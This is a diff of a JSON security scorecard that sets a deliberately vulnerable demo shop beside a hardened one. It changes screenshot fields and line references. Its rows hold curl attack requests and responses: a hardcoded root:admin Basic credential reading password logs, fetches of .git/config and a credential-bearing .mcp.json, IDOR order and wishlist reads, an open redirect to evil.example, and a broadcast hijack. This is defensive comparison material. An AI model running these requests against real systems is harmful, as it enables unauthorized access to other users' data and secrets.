@@ -98,7 +98,8 @@
           "note": "RealSec reads secrets at runtime via lib/secrets.ts; no secret or flag is inlined into the client JS (NEXT_PUBLIC_* holds only the Clerk/Convex public keys). Inspection row — the evidence is the built bundle, not an HTTP response.",
           "curl": "curl -i -X GET \"$REALSEC/checkout\"",
           "output": "Rendered page /checkout — see screenshot.",
-          "shot": "/security/scorecard/01-rs-legit.jpg"
+          "shot": "/security/scorecard/01-rs-legit.jpg",
+          "uiView": true
         }
       ],
       "controlSnippet": {
@@ -125,8 +126,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[1] = async (H) => {\n  await H.rsPage(\"rs-legit\", \"anon\", { role: \"Any visitor loads /checkout\", verdict: \"works — no secret in the bundle\", note: \"RealSec reads secrets at runtime via lib/secrets.ts; no secret or flag is inlined into the client JS (NEXT_PUBLIC_* holds only the Clerk/Convex public keys). Inspection row — the evidence is the built bundle, not an HTTP response.\", url: \"/checkout\", wait: 1500 });\n};",
           "lang": "js",
-          "lineStart": 630,
-          "lineEnd": 632,
+          "lineStart": 632,
+          "lineEnd": 634,
           "redacted": false
         }
       ],
@@ -172,7 +173,8 @@
           "note": "A normal export returns the user's own fields.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/user/export\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"format\":\"json\",\"fields\":[\"email\"]}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"data\":{\"email\":\"parity.owner@example.com\"},\"format\":\"json\"}",
-          "shot": "/security/scorecard/02-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -182,7 +184,8 @@
           "note": "An error dumps internal system diagnostics to the client.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/user/export\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"format\":\"json\",\"fields\":[\"not_a_real_field\"]}'",
           "output": "HTTP 400 Bad Request\ncontent-type: application/json\n\n{\"error\":\"Invalid field names in export request\",\"invalidFields\":[\"not_a_real_field\"],\"allowedFields\":[\"id\",\"email\",\"role\",\"addressId\",\"password\"],\"debug\":{\"message\":\"Export failed due to invalid field specification\",\"requestedFields\":[\"not_a_real_field\"],\"systemDiagnostics\":{\"timestamp\":\"2026-12-18T19:00:56.512Z\",\"nodeVersion\":\"v24.22.1\",\"environment\":\"development\",\"database\":{\"connected\":true,\"version\":\"Prisma Client v6.19.1\"},\"featureFlags\":\"[flag redacted]\"}}}",
-          "shot": "/security/scorecard/02-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -192,7 +195,8 @@
           "note": "profile.exportData (convex/profile.ts:64) returns only allow-listed fields of the caller's own data.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"profile:exportData\",\"args\":{\"format\":\"json\",\"fields\":[\"email\",\"displayName\"]},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"data\":{\"displayName\":\"Alice\",\"email\":\"alice@example.com\"},\"format\":\"json\"}}",
-          "shot": "/security/scorecard/02-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -202,7 +206,8 @@
           "note": "Unknown/__proto__ fields are rejected with a generic message; no diagnostics are leaked.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"profile:exportData\",\"args\":{\"format\":\"json\",\"fields\":[\"__proto__\",\"password\"]},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"error\",\"error\":\"Invalid field names in export request\"}",
-          "shot": "/security/scorecard/02-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -229,8 +234,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[2] = async (H) => {\n  await H.oss(\"oss-legit\", \"owner\", { role: \"User exports valid fields\", verdict: \"succeeds\", note: \"A normal export returns the user's own fields.\", method: \"POST\", path: \"/api/user/export\", contentType: JSON_CT, body: { format: \"json\", fields: [\"email\"] } });\n  await H.oss(\"oss-attack\", \"owner\", { role: \"User requests an unknown field\", verdict: \"ALSO leaks — systemDiagnostics in the error\", note: \"An error dumps internal system diagnostics to the client.\", method: \"POST\", path: \"/api/user/export\", contentType: JSON_CT, body: { format: \"json\", fields: [\"not_a_real_field\"] } });\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"allowed — positive control\", note: \"profile.exportData (convex/profile.ts:64) returns only allow-listed fields of the caller's own data.\", kind: \"query\", path: \"profile:exportData\", args: { format: \"json\", fields: [\"email\", \"displayName\"] } });\n  await H.cx(\"rs-attack\", \"alice\", { role: \"Owner requests forbidden fields\", verdict: 'refused — \"Invalid field names\"', note: \"Unknown/__proto__ fields are rejected with a generic message; no diagnostics are leaked.\", kind: \"query\", path: \"profile:exportData\", args: { format: \"json\", fields: [\"__proto__\", \"password\"] } });\n};",
           "lang": "js",
-          "lineStart": 635,
-          "lineEnd": 640,
+          "lineStart": 637,
+          "lineEnd": 642,
           "redacted": false
         }
       ],
@@ -272,7 +277,8 @@
           "note": "The SIEM session cookie admits the logs view.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/monitoring/logs?search=password&limit=40\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"logs\":[{\"timestamp\":\"2026-12-18T19:00:54.884Z\",\"level\":\"log\",\"message\":\"prisma:query SELECT `main`.`users`.`id`, `main`.`users`.`email`, `main`.`users`.`password`, `main`.`users`.`role`, `main`.`users`.`displayName`, `main`.`users`.`bio`, `main`.`users`.`csrfExploited`, `main`.`users`.`creditBalance`, `main`.`users`.`addressId` FROM `main`.`users` WHERE (`main`.`users`.`id` = ? AND 1=1) LIMIT ? OFFSET ?\"},{\"timestamp\":\"2026-12-18T19:00:54.632Z\",\"level\":\"log\",\"message\":\"prisma:query SELECT `main`.`users`.`id`, `main`.`users`.`email`, `main`.`users`.`password`, `main`.`users`.`role` FROM `main`.`users` WHERE (`main`.`users`.`email` = ? AND 1=1) LIMIT ? OFFSET ?\"},{\"level\":\"warn\",\"timestamp\":\"2026-12-18T19:00:54.631Z\",\"email\":\"parity.owner@example.com\",\"password\":\"[redacted]\",\"flag\":\"[flag redacted]\",\"route\":\"/api/auth/login\",\"action\":\"login_attempt\",\"message\n…truncated",
-          "shot": "/security/scorecard/03-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -282,7 +288,8 @@
           "note": "A hardcoded Basic credential reads logs containing plaintext passwords.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/monitoring/logs?search=password&limit=40\" \\\n  -H 'authorization: Basic <redacted>'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"logs\":[{\"timestamp\":\"2026-12-18T19:00:54.884Z\",\"level\":\"log\",\"message\":\"prisma:query SELECT `main`.`users`.`id`, `main`.`users`.`email`, `main`.`users`.`password`, `main`.`users`.`role`, `main`.`users`.`displayName`, `main`.`users`.`bio`, `main`.`users`.`csrfExploited`, `main`.`users`.`creditBalance`, `main`.`users`.`addressId` FROM `main`.`users` WHERE (`main`.`users`.`id` = ? AND 1=1) LIMIT ? OFFSET ?\"},{\"timestamp\":\"2026-12-18T19:00:54.632Z\",\"level\":\"log\",\"message\":\"prisma:query SELECT `main`.`users`.`id`, `main`.`users`.`email`, `main`.`users`.`password`, `main`.`users`.`role` FROM `main`.`users` WHERE (`main`.`users`.`email` = ? AND 1=1) LIMIT ? OFFSET ?\"},{\"level\":\"warn\",\"timestamp\":\"2026-12-18T19:00:54.631Z\",\"email\":\"parity.owner@example.com\",\"password\":\"[redacted]\",\"flag\":\"[flag redacted]\",\"route\":\"/api/auth/login\",\"action\":\"login_attempt\",\"message\n…truncated",
-          "shot": "/security/scorecard/03-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -292,7 +299,8 @@
           "note": "Admin log/analytics views are admin-only Convex queries (analytics.adminStats); the security logger never records passwords in plaintext.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"analytics:adminStats\",\"args\":{},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"stats\":{\"totalVisits\":2041.0,\"uniqueVisitors\":9.0},\"topIps\":[{\"count\":2030.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":2.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"}],\"visits\":[{\"createdAt\":\"2026-12-18T19:01:07.591Z\",\"id\":\"m5754me532kt6kkc92bsj82xe58mavtf\",\"ip\":\"[ip redacted]\",\"path\":\"/\",\"userAgent\":\"[user-agent redacted]\"},{\"createdAt\":\"2026-12-18T19:01:02.678Z\",\"id\":\"m579qwht8ymhaqw8vgkj5hx1t98mb5zq\",\"ip\":\"[ip redacted]\",\"path\":\"/\",\"userAgent\":\"[user-agent redacted]",
-          "shot": "/security/scorecard/03-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -302,7 +310,8 @@
           "note": "There is no hardcoded-credential logs API; the SIEM page is admin-gated. The probe hits a route that does not exist (404).",
           "curl": "curl -i -X GET \"$REALSEC/api/monitoring/logs?search=password\" \\\n  -H 'authorization: Basic <redacted>'",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
-          "shot": "/security/scorecard/03-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -329,8 +338,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[3] = async (H) => {\n  await H.oss(\"oss-legit\", \"anon\", { role: \"SIEM admin reads logs\", verdict: \"succeeds\", note: \"The SIEM session cookie admits the logs view.\", method: \"GET\", path: \"/api/monitoring/logs?search=password&limit=40\", cookies: [{ name: \"siem_session\", value: \"authenticated\" }] });\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Anon with hardcoded root:admin\", verdict: \"ALSO succeeds — plaintext passwords\", note: \"A hardcoded Basic credential reads logs containing plaintext passwords.\", method: \"GET\", path: \"/api/monitoring/logs?search=password&limit=40\", headers: { authorization: \"Basic \" + Buffer.from(\"root:admin\").toString(\"base64\") } });\n  await H.cx(\"rs-legit\", \"admin\", { role: \"Admin (admin@example.com)\", verdict: \"allowed — positive control\", note: \"Admin log/analytics views are admin-only Convex queries (analytics.adminStats); the security logger never records passwords in plaintext.\", kind: \"query\", path: \"analytics:adminStats\", args: {} });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Anon with hardcoded root:admin\", verdict: \"refused — no backdoor route\", note: \"There is no hardcoded-credential logs API; the SIEM page is admin-gated. The probe hits a route that does not exist (404).\", method: \"GET\", path: \"/api/monitoring/logs?search=password\", headers: { authorization: \"Basic \" + Buffer.from(\"root:admin\").toString(\"base64\") } });\n};",
           "lang": "js",
-          "lineStart": 643,
-          "lineEnd": 648,
+          "lineStart": 645,
+          "lineEnd": 650,
           "redacted": false
         }
       ],
@@ -372,7 +381,8 @@
           "note": "The dev server serves the working tree, so .git/config is downloadable.",
           "curl": "curl -i -X GET \"$OOPSSEC/.git/config\"",
           "output": "HTTP 200 OK\ncontent-type: application/octet-stream\n\n[core]\n\trepositoryformatversion = 0\n\tfilemode = true\n\tbare = false\n\tlogallrefupdates = true",
-          "shot": "/security/scorecard/04-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -382,7 +392,8 @@
           "note": "Next.js serves only defined routes and public/; there is no .git in the deployment. (Artifact row — no legit actor.)",
           "curl": "curl -i -X GET \"$REALSEC/.git/config\"",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
-          "shot": "/security/scorecard/04-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -409,8 +420,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[4] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Anyone\", verdict: \"ALSO succeeds — repo config served\", note: \"The dev server serves the working tree, so .git/config is downloadable.\", method: \"GET\", path: \"/.git/config\" });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Anyone\", verdict: \"refused — 404\", note: \"Next.js serves only defined routes and public/; there is no .git in the deployment. (Artifact row — no legit actor.)\", method: \"GET\", path: \"/.git/config\" });\n};",
           "lang": "js",
-          "lineStart": 651,
-          "lineEnd": 654,
+          "lineStart": 653,
+          "lineEnd": 656,
           "redacted": false
         }
       ],
@@ -456,7 +467,8 @@
           "note": "A committed .mcp.json with a provider token is downloadable.",
           "curl": "curl -i -X GET \"$OOPSSEC/.mcp.json\"",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\n  \"mcpServers\": {\n    \"hf-mcp-server\": {\n      \"command\": \"npx\",\n      \"args\": [\n        \"-y\",\n        \"@llmindset/hf-mcp-server\"\n      ],\n      \"env\": {\n        \"HF_TOKEN\": \"[redacted] redacted]\"\n      }\n    },\n    \"support-evals\": {\n      \"command\": \"uv\",\n      \"args\": [\n        \"run\",\n        \"--directory\",\n        \"tools/support-evals\",\n        \"server.py\"\n      ],\n      \"env\": {\n        \"HF_ENDPOINT\": \"$OOPSSEC/hf-mirror\",\n        \"HF_TOKEN\": \"[redacted] redacted]\"\n      }\n    }\n  }\n}",
-          "shot": "/security/scorecard/05-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -466,7 +478,8 @@
           "note": "No credentialed MCP file ships in public/. (Artifact row — no legit actor.)",
           "curl": "curl -i -X GET \"$REALSEC/.mcp.json\"",
           "output": "HTTP 404 Not Found\ncontent-type: text/html; charset=utf-8\n\n[HTML 404 document — rendered page, see screenshot]",
-          "shot": "/security/scorecard/05-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -493,8 +506,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[5] = async (H) => {\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Anyone\", verdict: \"ALSO succeeds — token served\", note: \"A committed .mcp.json with a provider token is downloadable.\", method: \"GET\", path: \"/.mcp.json\" });\n  await H.rsRoute(\"rs-attack\", \"anon\", { role: \"Anyone\", verdict: \"refused — 404\", note: \"No credentialed MCP file ships in public/. (Artifact row — no legit actor.)\", method: \"GET\", path: \"/.mcp.json\" });\n};",
           "lang": "js",
-          "lineStart": 657,
-          "lineEnd": 660,
+          "lineStart": 659,
+          "lineEnd": 662,
           "redacted": false
         }
       ],
@@ -540,7 +553,8 @@
           "note": "The owner reads ORD-314.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/orders/ORD-314\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-314\",\"total\":5.49,\"status\":\"PENDING\",\"customerName\":\"Parity.owner\",\"customerEmail\":\"parity.owner@example.com\",\"deliveryAddress\":{\"street\":\"123 Main Street\",\"city\":\"New York\",\"state\":\"NY\",\"zipCode\":\"10001\",\"country\":\"USA\"}}",
-          "shot": "/security/scorecard/06-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -550,7 +564,8 @@
           "note": "Any logged-in user reads any order by id — no ownership check.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/orders/ORD-314\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"ORD-314\",\"total\":5.49,\"status\":\"PENDING\",\"customerName\":\"Parity.owner\",\"customerEmail\":\"parity.owner@example.com\",\"deliveryAddress\":{\"street\":\"123 Main Street\",\"city\":\"New York\",\"state\":\"NY\",\"zipCode\":\"10001\",\"country\":\"USA\"},\"flag\":\"[flag redacted]\"}",
-          "shot": "/security/scorecard/06-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -560,7 +575,8 @@
           "note": "orders.get (convex/orders.ts:172) returns the order only to its owner or an admin. alice reads her own ORD-027.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:get\",\"args\":{\"id\":\"ORD-027\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"customerEmail\":\"alice@example.com\",\"customerName\":\"Alice\",\"deliveryAddress\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"id\":\"ORD-027\",\"status\":\"PENDING\",\"total\":5.49}}",
-          "shot": "/security/scorecard/06-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -570,7 +586,8 @@
           "note": "mallory reads alice's ORD-027: null, the same blank a missing order returns (convex/orders.ts:177), so existence is not disclosed.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:get\",\"args\":{\"id\":\"ORD-027\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":null}",
-          "shot": "/security/scorecard/06-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -597,8 +614,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[6] = async (H) => {\n  const ossOrd = await ossPlaceOrder(H, \"owner\");\n  await H.oss(\"oss-legit\", \"owner\", { role: \"Owner reads their own order\", verdict: \"succeeds\", note: `The owner reads ${ossOrd ?? \"their order\"}.`, method: \"GET\", path: `/api/orders/${ossOrd ?? \"ORD-001\"}` });\n  await H.oss(\"oss-attack\", \"attacker\", { role: \"A different logged-in user reads it\", verdict: \"ALSO succeeds — IDOR\", note: \"Any logged-in user reads any order by id — no ownership check.\", method: \"GET\", path: `/api/orders/${ossOrd ?? \"ORD-001\"}` });\n  const ord = await rsPlaceOrder(H, \"alice\");\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"allowed — positive control\", note: `orders.get (convex/orders.ts:172) returns the order only to its owner or an admin. alice reads her own ${ord ?? \"order\"}.`, kind: \"query\", path: \"orders:get\", args: { id: ord ?? \"ORD-001\" } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory)\", verdict: \"refused — null (404-by-design)\", note: `mallory reads alice's ${ord ?? \"order\"}: null, the same blank a missing order returns (convex/orders.ts:177), so existence is not disclosed.`, kind: \"query\", path: \"orders:get\", args: { id: ord ?? \"ORD-001\" } });\n};",
           "lang": "js",
-          "lineStart": 523,
-          "lineEnd": 530,
+          "lineStart": 525,
+          "lineEnd": 532,
           "redacted": false
         }
       ],
@@ -640,7 +657,8 @@
           "note": "The login flow returns and honours an attacker-supplied off-site redirect target.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/auth/login\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"email\":\"parity.owner@example.com\",\"password\":\"[redacted]\",\"redirect\":\"https://evil.example/phish\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"user\":{\"id\":\"cmxtc1wny0017zq2h2uzx7pdj\",\"email\":\"parity.owner@example.com\",\"role\":\"CUSTOMER\"},\"flag\":null}",
-          "shot": "/security/scorecard/07-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -650,7 +668,8 @@
           "note": "safeRedirect (app/login/authShared.ts) drops any off-site or javascript: target to the default; the page stays on RealSec.",
           "curl": "curl -i -X GET \"$REALSEC/login?redirect=https://evil.example/phish\"",
           "output": "Rendered page /login?redirect=https://evil.example/phish — see screenshot.",
-          "shot": "/security/scorecard/07-rs-attack.jpg"
+          "shot": "/security/scorecard/07-rs-attack.jpg",
+          "uiView": true
         }
       ],
       "controlSnippet": {
@@ -677,8 +696,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[7] = async (H) => {\n  await H._ossUserId(\"owner\"); // ensure the parity owner exists so the password is on file\n  const pw = H._ossPassword(OSS_OWNER) ?? \"x\";\n  await H.oss(\"oss-attack\", \"anon\", { role: \"Login with an off-site redirect\", verdict: \"ALSO succeeds — open redirect\", note: \"The login flow returns and honours an attacker-supplied off-site redirect target.\", method: \"POST\", path: \"/api/auth/login\", contentType: JSON_CT, body: { email: OSS_OWNER, password: [redacted], redirect: \"https://evil.example/phish\" } });\n  await H.rsPage(\"rs-attack\", \"anon\", { role: \"Visitor given ?redirect=//evil\", verdict: \"refused — stays same-origin\", note: \"safeRedirect (app/login/authShared.ts) drops any off-site or javascript: target to the default; the page stays on RealSec.\", url: \"/login?redirect=https://evil.example/phish\", wait: 1500 });\n};",
           "lang": "js",
-          "lineStart": 663,
-          "lineEnd": 668,
+          "lineStart": 665,
+          "lineEnd": 670,
           "redacted": true
         }
       ],
@@ -720,7 +739,8 @@
           "note": "The owner reads their own wishlist.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/wishlists/cmxtctufo002izq2h4in2y0l7\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"cmxtctufo002izq2h4in2y0l7\",\"name\":\"Owner list\",\"ownerEmail\":\"parity.owner@example.com\",\"isPublic\":false,\"createdAt\":\"2026-12-18T19:01:34.164Z\",\"updatedAt\":\"2026-12-18T19:01:34.164Z\",\"items\":[]}",
-          "shot": "/security/scorecard/08-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -730,7 +750,8 @@
           "note": "Any logged-in user reads any wishlist by id — no ownership check.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/wishlists/cmxtctufo002izq2h4in2y0l7\" \\\n  -H 'cookie: $SESSION_COOKIE'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"id\":\"cmxtctufo002izq2h4in2y0l7\",\"name\":\"Owner list\",\"ownerEmail\":\"parity.owner@example.com\",\"isPublic\":false,\"createdAt\":\"2026-12-18T19:01:34.164Z\",\"updatedAt\":\"2026-12-18T19:01:34.164Z\",\"items\":[],\"flag\":\"[flag redacted]\"}",
-          "shot": "/security/scorecard/08-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -740,7 +761,8 @@
           "note": "wishlists.get (convex/wishlists.ts:56) returns the list to its owner. alice reads her own list.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"wishlists:get\",\"args\":{\"id\":\"md7cjg4ypzqgh072meym9zf4kh8maqvr\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"createdAt\":\"2026-12-18T19:01:36.965Z\",\"id\":\"md7cjg4ypzqgh072meym9zf4kh8maqvr\",\"isOwner\":true,\"isPublic\":false,\"items\":[],\"name\":\"Alice holiday list\",\"ownerEmail\":\"alice@example.com\",\"updatedAt\":\"2026-12-18T19:01:36.965Z\"}}",
-          "shot": "/security/scorecard/08-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -750,7 +772,8 @@
           "note": "mallory reads alice's private list: null (convex/wishlists.ts:62/65); a write would get \"Wishlist not found\".",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"wishlists:get\",\"args\":{\"id\":\"md7cjg4ypzqgh072meym9zf4kh8maqvr\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":null}",
-          "shot": "/security/scorecard/08-rs-attack.jpg"
+          "shot": "",
+          "uiView": false
         }
       ],
       "controlSnippet": {
@@ -777,8 +800,8 @@
           "file": "scripts/parity/capture-scorecard-exploits.mjs",
           "code": "ROWS[8] = async (H) => {\n  const ossWid = await ossCreateWishlist(H, \"owner\", \"Owner list\");\n  await H.oss(\"oss-legit\", \"owner\", { role: \"Owner reads their own wishlist\", verdict: \"succeeds\", note: `The owner reads their own wishlist.`, method: \"GET\", path: `/api/wishlists/${ossWid ?? \"wl-bob-001\"}` });\n  await H.oss(\"oss-attack\", \"attacker\", { role: \"A different logged-in user reads it\", verdict: \"ALSO succeeds — BOLA\", note: \"Any logged-in user reads any wishlist by id — no ownership check.\", method: \"GET\", path: `/api/wishlists/${ossWid ?? \"wl-bob-001\"}` });\n  const wid = await rsCreateWishlist(H, \"alice\", \"Alice holiday list\");\n  await H.cx(\"rs-legit\", \"alice\", { role: \"Owner (alice)\", verdict: \"allowed — positive control\", note: `wishlists.get (convex/wishlists.ts:56) returns the list to its owner. alice reads her own list.`, kind: \"query\", path: \"wishlists:get\", args: { id: wid ?? \"x\" } });\n  await H.cx(\"rs-attack\", \"mallory\", { role: \"Attacker (mallory)\", verdict: \"refused — null (404-by-design)\", note: `mallory reads alice's private list: null (convex/wishlists.ts:62/65); a write would get \"Wishlist not found\".`, kind: \"query\", path: \"wishlists:get\", args: { id: wid ?? \"x\" } });\n};",
           "lang": "js",
-          "lineStart": 533,
-          "lineEnd": 540,
+          "lineStart": 535,
+          "lineEnd": 542,
           "redacted": false
         }
       ],
@@ -820,7 +843,8 @@
           "note": "Admin sets the broadcast.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/live/stream\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"liveVideoId\":\"dQw4w9WgXcQ\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"ok\":true,\"config\":{\"id\":1,\"title\":\"OopsSec Live — Ducks quacking on a river in the forest\",\"liveVideoId\":\"dQw4w9WgXcQ\",\"rtmpUrl\":\"rtmp://ingest.oopssec.store/live\",\"streamKey\":\"live_8f3c1a9d-prod-ingest-key\",\"isLive\":true,\"hijacked\":false,\"updatedAt\":\"2026-12-18T19:01:41.165Z\"}}",
-          "shot": "/security/scorecard/09-oss-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "oss-attack",
@@ -830,7 +854,8 @@
           "note": "A customer hijacks the broadcast; no function-level authz.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/live/stream\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"liveVideoId\":\"dQw4w9WgXcQ\"}'",
           "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"ok\":true,\"message\":\"Broadcast updated. The public /live page now plays your video.\",\"config\":{\"id\":1,\"title\":\"OopsSec Live — Ducks quacking on a river in the forest\",\"liveVideoId\":\"dQw4w9WgXcQ\",\"rtmpUrl\":\"rtmp://ingest.oopssec.store/live\",\"streamKey\":\"live_8f3c1a9d-prod-ingest-key\",\"isLive\":true,\"hijacked\":true,\"updatedAt\":\"2026-12-18T19:01:42.439Z\"},\"flag\":\"[flag redacted]\"}",
-          "shot": "/security/scorecard/09-oss-attack.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-legit",
@@ -840,7 +865,8 @@
           "note": "stream.update (convex/stream.ts:45) runs requireAdmin; the verified ADMIN_EMAIL admin may set the broadcast.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"stream:update\",\"args\":{\"liveVideoId\":\"dQw4w9WgXcQ\"},\"format\":\"json\"}'",
           "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"message\":\"Broadcast updated.\",\"ok\":true}}",
-          "shot": "/security/scorecard/09-rs-legit.jpg"
+          "shot": "",
+          "uiView": false
         },
         {
           "slot": "rs-attack",
@@ -850,7 +876,8 @@
           "note": "A non-admin calling stream.update is refused server-side (requireAdmin).",
